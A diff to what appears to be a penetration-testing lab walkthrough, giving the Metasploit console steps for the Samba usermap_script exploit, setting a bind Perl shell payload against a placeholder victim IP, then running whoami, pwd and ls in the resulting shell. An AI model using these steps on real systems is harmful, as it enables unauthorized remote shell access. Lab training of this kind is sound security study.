@@ -10,11 +10,16 @@ Samba usermap_script
 --------------------
 
     search samba
-    use multi/samba/usermap_script
-    set RHOST 192.168.99.100
+    use exploit/multi/samba/usermap_script
+    info
+    services -S samba
+    set RHOST LINUX_VICTIM_IP
     show payloads
     set payload cmd/unix/bind_perl
     exploit
+
+try some bash commands `whoami`,`pwd`,`ls`
+
 ctrl z to make it a background session
 
 ## Extensions
